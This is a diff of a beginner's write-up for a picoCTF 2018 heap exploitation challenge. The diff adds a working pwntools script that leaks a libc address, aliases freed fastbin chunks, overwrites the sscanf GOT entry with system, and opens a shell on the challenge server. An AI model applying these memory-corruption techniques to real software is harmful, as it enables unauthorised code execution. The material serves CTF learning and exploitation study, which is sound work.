@@ -1,4 +1,4 @@
-I'm new to security, so I did not even know about fastbins when I was tackling this challenge. So my solution only uses the most basic understanding of fastbins: each size has a LIFO freelist. It does not even make use of double-free. As a result the solution may not be the shortest, but I thought it'd be interesting to share anyway.
+I'm new to security, so I did not even know about fastbins when I was tackling this challenge. So my solution only uses the most basic understanding of fastbins: each size has a LIFO freelist. It **does not even make use of double-free**. As a result the solution may not be the shortest, but it's also interesting that I **did not need to leak a heap address**, so I thought it'd be interesting to share.
 
 # The source
 
@@ -19,7 +19,7 @@ First a few observations about the source:
 
 
 # Heap Leak
-The official hint tells us we should leak both a heap and libc address. Let's first see how we can leak a heap address:
+The official hint tells us we should leak both a heap and libc address. Even though in my approach I did not end up needing the heap address, it's helpful to do this first because libc address is harder to leak.
 
 * `0 0` to push two zeros to the stack. We'll use this later.
 * `: F 1 0` to define `F`.
@@ -31,15 +31,13 @@ The official hint tells us we should leak both a heap and libc address. Let's fi
 * `=` to print it out.
 
 # libc leak
-To leak libc we need to supply an arbitrary address ourselves; not only that, but we also need to dereference the address before printing it. L2 (printf of the function's name) is the only one that dereferences, so we'll use that.
+To leak libc we need to supply an arbitrary address ourselves; not only that, but we also need to dereference the address before printing it. L2 leak (printf of the function's name) is the only one that dereferences, so we'll use that.
 
 * `0 0 : F 1 0 : G 1 : F 1 0 G 4194322 G`: So far the same as the heap leak. We've defined `>` whose memory is aliased to the first stack element.
 * `: H 1 >` to define a function `H` that simply calls `>`. We do this because the next step will change the name of the function so we can't call it directly anymore. By defining `H`, we eagerly store a pointer to the function `>`, so we can invoke it directly later.
-* `= 6298512` to pop the stack element and then push a new one with 0x601b90 (GOT of `puts`) as the value. This overwrites `>`'s name to the address of `puts`.
-* `H` to invoke the function, which prints the name of the function (address of `puts`), and also puts the address of the first stack element to the stack.
-* `=` to print the heap address.
-
-So with that, we managed to leak both libc and heap addresses at the same time.
+* `= 6298584` to pop the stack element and then push a new one with 0x601bd8 (GOT of `sscanf`) as the value. This overwrites `>`'s name to the address of `sscanf`.
+* `H` to invoke the function, which prints the name of the function (address of `sscanf`), and also puts the address of the first stack element to the stack.
+* `=` to also print the heap address (why not?)
 
 # Writing to GOT
 This is tricky. We need to invoke `memcpy(<GOT addr>, <ptr to ptr to system>, ...)`, so we need to control `ops` of both the old and new function, and to do that we need some struct to alias the memory and place a user-controlled value at the +8 position, and the only one that works is `operation` which has a `v` we control. However, if we alias a `funcdef` with an `operation`, the operation type aliases the name pointer, but none of 0 - 8 are valid pointers, and we need to reference the function by name in order to redefine it to call `memcpy`. So that doesn't work.
@@ -53,14 +51,31 @@ So here it goes:
 * `0` to push a stack element we'll use later. We'll call this stack element `S`. Stack is now `S` -> ...
 * `: A 1 0 : B 1 0` to define two functions `A` and `B`.
 * `: AR 1 : A 1 0 : BR 1 : B 1 0` which each redefines `A` and `B`. We'll refer to these instances of `funcdef` by `A'` and `B'` for clarity.
-* `BR AR`. The fastbin freelist now looks like `A'` -> `?` -> `?` -> `B'` -> `?` -> `?`. I used `?` because we won't care anymore what they actually contain.
-* `4194336` which aliases `A'` to a new stack element and points its name to `@` (0x400020) and ops to the previous stack frame which spells `CONSTANT <some heap addr>`. freelist is now `?` -> `?` -> `B'` -> `?` -> `?` and stack is now `A'` -> `S` -> ...
-* `: C 1 6298576`. Reading a function allocates 3 times and the last one is `ops`, which aliases `B'` and gets the memory values `(0x0, 0x601bd0)`, the latter being the GOT of `scanf` minus 8. freelist is now `?` -> `?` which is no longer interesting.
+* `AR` to free `A'` and puts it at the top of the fastbin freelist.
+* `4194336` which aliases `A'` to a new stack element and points its name to `@` (0x400020). Stack is now `A'` -> `S` -> ...
 * `AR` which defines `A'` which is now named `@`.
-* `: @ 1 <address of B'>`. This is a deterministic heap address we can calculate by gdb. This triggers a `memcpy` from the new `ops` that contain `(0x0, &B')` to `A'.ops` which is `A'.next` which is `S`. In other words this sets `S.next = &B'`. The stack is now `A'` -> `S` -> `B'` -> `scanf GOT - 8` -> (invalid)
-* `= = =` to pop 3 elements from the stack. Stack is now `scanf GOT - 8` -> (invalid).
-* `4194364` (0x40003C, the string `%`), which sets the stack to once again `B'` -> `scanf GOT - 8` -> (invalid), but now `B'` has `("%", scanf GOT - 8)`.
+* `: @ 1 6298576`. This triggers a `memcpy` from the new `ops` that contain `(0x0, sscanf GOT - 8)` to `A'.ops` which is `A'.next` which is `S`. In other words this sets `S.next = sscanf GOT - 8`. The stack is now `A'` -> `S` -> `scanf GOT - 8` -> (invalid)
+* `= =` to pop `A'` and `S`. Stack is now `sscanf GOT - 8` -> (invalid).
+* `BR` which frees `B'` and puts it on top of the fastbin freelist.
+* `4194364` (0x40003C, the string `%`), which sets the stack to `B'` -> `scanf GOT - 8` -> (invalid) and also aliases the function `B'` and sets its memory to `("%", sscanf GOT - 8)`.
 * `BR`, which defines `B'` which is now named `%`.
-* `: % 1 <&system>`. Triggers `memcpy` to write &system to scanf GOT. It happens to also overwrite the previous GOT entry (which is `malloc`) to 0, but we don't care anymore.
-* `/bin/sh` which triggers `scanf` on it which gives us a shell.
+* `: % 1 <&system>`. Triggers `memcpy` to write &system to sscanf GOT. It happens to also overwrite the previous GOT entry (which is `malloc`) to 0, but that's OK.
+* `/bin/sh` which triggers `sscanf` on it to give us a shell.
 
+To put it all together here's the script:
+
+```
+from pwn import *
+
+sscanf_got = 0x601bd8
+name1 = 0x400012 # ">"
+name2 = 0x400020 # "@"
+name3 = 0x40003c # "%"
+
+p = remote('2018shell3.picoctf.com', 53084)
+p.send('0 0 0 : F 1 0 : G 1 : F 1 0 G %s G : H 1 > = %s H = 0 : A 1 0 : B 1 0 : AR 1 : A 1 0 : BR 1 : B 1 0 AR\n' % (name1, sscanf_got))
+system_addr = u64(p.recvline_regex("Running .....\x7f")[len("Running "):] + '\0\0') + 0x45390 - 0x6bad0
+print 'system is at', hex(system_addr)
+p.send('%s AR : @ 1 %s = = BR %s BR : %% 1 %s /bin/sh\n' % (name2, sscanf_got - 8, name3, system_addr))
+p.interactive()
+```
